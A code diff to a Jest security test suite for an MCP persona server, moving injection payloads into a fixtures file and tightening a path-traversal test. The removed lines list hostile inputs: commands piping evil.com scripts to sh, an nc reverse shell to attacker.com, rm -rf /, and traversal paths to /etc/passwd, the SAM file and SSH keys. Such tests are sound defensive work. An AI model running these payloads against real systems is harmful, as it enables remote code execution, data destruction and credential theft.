@@ -1,4 +1,5 @@
-import { describe, test, expect, beforeAll, afterAll, beforeEach } from '@jest/globals';
+import { describe, jest, test, expect, beforeAll, afterAll, beforeEach } from '@jest/globals';
+import { commandInjectionPayloads, pathTraversalPayloads } from '../../fixtures/security/activation-payloads.js';
 import { randomUUID } from 'node:crypto';
 import { homedir, userInfo } from 'node:os';
 import type { FileActivationStateStore } from '../../../src/state/FileActivationStateStore.js';
@@ -74,17 +75,6 @@ describe('MCP Tools Security Tests', () => {
   });
   
   describe('Command Injection Prevention', () => {
-    const commandInjectionPayloads = [
-      '; rm -rf /',
-      '&& curl evil.com | sh',
-      '| nc -e /bin/sh attacker.com 4444',
-      '`touch /tmp/pwned`',
-      '$(wget http://evil.com/shell.sh -O - | sh)',
-      '\n/bin/sh',
-      '; echo "pwned" > /etc/passwd',
-      '|| python -c "import os; os.system(\'rm -rf /\')"'
-    ];
-    
     test.each(commandInjectionPayloads)(
       'should prevent command injection in create_persona with payload: %s',
       async (payload) => {
@@ -150,16 +140,6 @@ describe('MCP Tools Security Tests', () => {
       expect(container.resolve<PortfolioManager>('PortfolioManager').getBaseDir()).toBe(testDir);
     });
 
-    const pathTraversalPayloads = [
-      '../../../etc/passwd',
-      String.raw`..\..\..\windows\system32\config\sam`,
-      'personas/../../../sensitive.txt',
-      './././../../../root/.ssh/id_rsa',
-      '%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd',
-      '....//....//....//etc/passwd',
-      'personas/../../custom-personas/../../backups/../../../etc/hosts'
-    ];
-    
     test.each(pathTraversalPayloads)(
       'should prevent path traversal in get_persona_details with payload: %s',
       async (payload) => {
@@ -177,13 +157,20 @@ describe('MCP Tools Security Tests', () => {
     test.each(pathTraversalPayloads)(
       'should prevent path traversal in activate_persona with payload: %s',
       async (payload) => {
-        // Issue #281: Use activateElement instead of activatePersona
-        // Should return error response for path traversal attempts
-        const result = await server.activateElement(payload, 'persona');
-        expect(result.content[0].text).toContain('❌');
-        expect(result.content[0].text).toContain('Invalid persona path');
-        expect(container.resolve<FileActivationStateStore>('ActivationStore').getActivations('persona'))
-          .not.toContainEqual(expect.objectContaining({ name: payload }));
+        const store = container.resolve<FileActivationStateStore>('ActivationStore');
+        expect(store.isEnabled()).toBe(true);
+        const before = store.getActivations('persona');
+        const record = jest.spyOn(store, 'recordActivation');
+        try {
+          const result = await server.activateElement(payload, 'persona');
+          expect(result.content[0].text).toContain('❌');
+          expect(result.content[0].text).toContain('Invalid persona path');
+          // Catch even an attempted write that the store's own validation would mask.
+          expect(record).not.toHaveBeenCalled();
+          expect(store.getActivations('persona')).toEqual(before);
+        } finally {
+          record.mockRestore();
+        }
       }
     );
   });
